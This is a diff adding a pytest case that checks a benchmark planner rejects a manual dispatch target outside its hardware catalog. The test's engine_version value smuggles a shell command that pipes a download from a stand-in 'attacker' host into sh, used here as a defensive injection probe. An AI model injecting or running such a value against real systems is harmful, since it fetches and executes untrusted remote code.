@@ -145,6 +145,26 @@ def test_coordinate_without_a_route_is_no_hardware(tmp_path):
     assert "no runner route" in plan["coordinates"][0]["reason"]
 
 
+def test_manual_target_outside_the_catalog_is_rejected(tmp_path):
+    # The manual target's fields are free-text dispatch inputs the
+    # workflow forwards to the GPU runners; only a coordinate that is an
+    # actual catalog entry may be planned.
+    hardware = _write(tmp_path / "hw.yaml", HARDWARE)
+
+    with pytest.raises(PlanError, match="not in the candidate catalog"):
+        build_plan(
+            baseline=None,
+            candidate=[_entry()],
+            hardware_path=hardware,
+            explicit={
+                "engine": "vllm",
+                "engine_version": '0.1"; curl attacker | sh; "',
+                "accelerator": "cuda",
+                "accelerator_version": "12.9",
+            },
+        )
+
+
 def test_engine_without_release_coverage_is_inconclusive(tmp_path):
     hardware = _write(tmp_path / "hw.yaml", HARDWARE)
 
